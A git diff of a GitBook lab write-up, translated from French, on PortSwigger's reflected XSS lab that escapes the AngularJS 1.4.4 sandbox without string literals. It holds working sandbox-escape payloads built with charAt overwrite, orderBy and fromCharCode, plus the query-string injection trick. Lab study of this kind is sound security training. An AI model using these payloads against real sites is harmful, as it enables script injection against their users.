@@ -1,14 +1,33 @@
 ---
+description: >-
+  AngularJS Sandbox Escape without Strings notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# AngularJS Sandbox Escape without Strings
 
-# Évasion du sandbox AngularJS sans chaînes
-
-### Reflected XSS with AngularJS sandbox escape without strings
+### Reflected XSS with AngularJS Sandbox Escape without Strings
 
 {% embed url="https://portswigger.net/web-security/cross-site-scripting/contexts/client-side-template-injection/lab-angular-sandbox-escape-without-strings" %}
 
-Reflected XSS sur AngularJS **1.4.4** — échapper au sandbox et exécuter `alert(1)` sans `$eval` ni littéraux string.
+Reflected XSS on AngularJS **1.4.4** — escape the sandbox and run `alert(1)` without `$eval` or string literals.
 
 <figure><img src="../../.gitbook/assets/image (3055).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -16,7 +35,7 @@ Reflected XSS sur AngularJS **1.4.4** — échapper au sandbox et exécuter `ale
 
 <figure><img src="../../.gitbook/assets/image (3056).png" alt=""><figcaption></figcaption></figure>
 
-**Code observé**
+**Code observed**
 
 ```javascript
 angular.module('labApp', []).controller('vulnCtrl',function($scope, $parse) {
@@ -29,14 +48,14 @@ angular.module('labApp', []).controller('vulnCtrl',function($scope, $parse) {
 
 **Tentatives**
 
-* Essai avec chaînes / $eval (n’a pas fonctionné) :\
-  `{{'a'.constructor.prototype.charAt=[].join;$eval('x=1} } };alert(1)//');}}`
-* On peut casser le parsing en injectant via la query string avec `&` :\
-  `&7+ 7` → `&7%2b7`
+* String test / $eval (not working): \
+`{{'a'.constructor.prototype.charAt=[].join;$eval('x=1} } };alert(1)//');}}`
+* Parsing can be broken by injecting via query string with `&`:\
+`&7+ 7` → `&7%2b7`
 
 <figure><img src="../../.gitbook/assets/image (3058).png" alt=""><figcaption></figcaption></figure>
 
-Construire dynamiquement `alert(1)` via `toString().constructor.fromCharCode(...)` et forcer l’évaluation par un filtre (`orderBy`) :
+Dynamically build `alert(1)` via `toString().constructor.fromCharCode(...)` and force filter evaluation (`orderBy`):
 
 <figure><img src="../../.gitbook/assets/image (3057).png" alt=""><figcaption></figcaption></figure>
 
@@ -46,7 +65,7 @@ toString().constructor.prototype.charAt=[].join; [1,2]|orderBy:toString().constr
 ```
 {% endcode %}
 
-> Ce fragment casse le parse et, en hex/ASCII, produit la chaîne `alert(0)`.
+" This fragment breaks the parse and, in hex/ASCII, produces the `alert(0)` string.
 
 **Payload (URL-encoded fourni)**
 
